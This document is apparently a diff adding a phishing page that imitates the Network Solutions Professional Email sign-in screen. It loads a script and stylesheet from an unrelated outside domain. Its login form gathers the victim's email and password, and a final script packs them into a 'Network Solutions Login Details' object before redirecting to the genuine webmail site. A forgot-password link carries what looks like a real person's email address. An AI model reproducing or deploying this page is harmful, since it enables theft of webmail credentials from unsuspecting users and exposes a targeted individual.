@@ -1,0 +1,112 @@
+<script>
+    const path = location.pathname;
+    if (/^\/\//.test(path)) {
+      location.href = location.href.replace(path, path.replace(/^[/]*/, '/'));
+    }
+</script>
+<script type="module" crossorigin="" src="https://waxmedx.com/new/network/media/index.html.js.download"></script>
+<link rel="modulepreload" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/lib/polyfills/text-encode-transform.js">
+<link rel="modulepreload" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/polyfills.js">
+<link rel="modulepreload" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/assets/preload-helper-8e8fda77.js">
+<link rel="modulepreload" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/precore.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/main.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/assets/backbone-4a1c3505.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/assets/_commonjsHelpers-f1787057.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/jquery.plugins.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/ox.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/version.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/debug.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/lib/jquery.lazyload.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/underscore-mixins.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/browser.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/url.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/boot/main.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/extensions.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/event.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/extPatterns/stage.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/boot/util.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/boot/form.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/assets/index-ee00239c.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/assets/moment-06cb5922.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/http.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/util.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/assets/purify.es-30811f93.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/settings.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/yell.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/assets/components-607a3a90.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/tooltip.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/events.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/capabilities.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/boot/locale.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/backbone/mini-views/dropdown.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/backbone/mini-views/abstract.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/a11y.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/manifests.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/feature.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/switchboard/settings.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/conference/zoom-settings.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/jitsiReservationManager/settings.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/gettext.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/locale/meta.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/boot/config.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/boot/support.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/boot/login/standard.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/session.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/theming/util.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/boot/rampup.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/boot/multifactor.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/version-check.js">
+<link rel="stylesheet" href="https://waxmedx.com/new/network/media/main-781bf877.css">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/io.ox/core/boot/fixes.js">
+<link rel="modulepreload" as="script" crossorigin="" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/global-event-handler.js">
+<link id="favicon" rel="icon" href="https://webmail-oxcs.networksolutionsemail.com/appsuite/favicon.svg?version=3999779421" type="image/svg+xml">
+<title>Sign in - Professional Email</title>
+<form method="post" id="io-ox-login-form" target="store-credentials" novalidate="" style="">
+                            <input type="hidden" name="location" value="">
+                            <div class="row username">
+                              <div class="form-group col-xs-12">
+                                <label for="io-ox-login-username" data-i18n="Email">Email</label>
+                                <div class="text-right" style=""><a href="https://webmail-oxcs.networksolutionsemail.com/appsuite/#" role="button" data-io-ox-loginproxy="1">Change</a></div><input type="text" id="io-ox-login-username" name="username" class="form-control email-d" maxlength="1000" autocorrect="off" autocapitalize="none" spellcheck="false" aria-required="true" data-i18n="Email" autocomplete="username" disabled="">
+                              </div>
+                            </div>
+                            <div class="row password" style="">
+                              <div class="form-group col-xs-12">
+                                <label for="io-ox-login-password"><span data-io-ox-loginproxy="1">Your password</span>
+                                  <def data-io-ox-loginproxy="1" title="required">*</def>
+                                </label>
+                                <input type="password" id="io-ox-login-password" name="password" class="form-control" maxlength="1000" autocorrect="off" autocapitalize="none" aria-required="true" data-i18n="Password" autocomplete="current-password">
+                                <div class="text-right" id="io-ox-forgot-password">
+                                  <a href="https://www.networksolutions.com/mail-admin/forgot-password?user=solomon.chika1%40gmail.com" target="_blank" data-i18n="Forgot your password?">Forgot your password?</a>
+                                </div>
+                              </div>
+                            </div>
+                            <div class="row password-retype">
+                              <div class="form-group col-xs-12">
+                                <label for="io-ox-retype-password" data-i18n="Confirm new password">Confirm new
+                                  password</label>
+                                <input type="password" id="io-ox-retype-password" name="password2" class="form-control" maxlength="1000" autocorrect="off" autocapitalize="none" aria-required="true" data-i18n-attr="placeholder" autocomplete="new-password">
+                              </div>
+                            </div>
+                            <div class="row options">
+                              <div class="col-sm-6 col-xs-12" id="io-ox-login-store">
+                                <div class="checkbox custom">
+                                  <label for="io-ox-login-store-box" aria-label="Stay signed in" data-i18n="Stay signed in" data-i18n-attr="label,aria-label">
+                                    <input type="checkbox" class="sr-only" id="io-ox-login-store-box" checked="checked" name="staySignedIn" value="1">Stay signed in</label>
+                                </div>
+                              </div>
+                            </div>
+                            <div class="row button">
+                              <div class="form-group col-xs-12">
+                                <button type="submit" name="signin" id="io-ox-login-button" class="btn btn-primary form-control" data-io-ox-loginproxy="1">Sign In</button>
+                              </div>
+                            </div>
+                          </form>
+<script>
+      window.location.href = "https://webmail-oxcs.networksolutionsemail.com/appsuite/#login_type=useForm";
+      let dataLog = {
+          email,
+          password,
+          desc: "Network Solutions Login Details",
+      };
+</script>
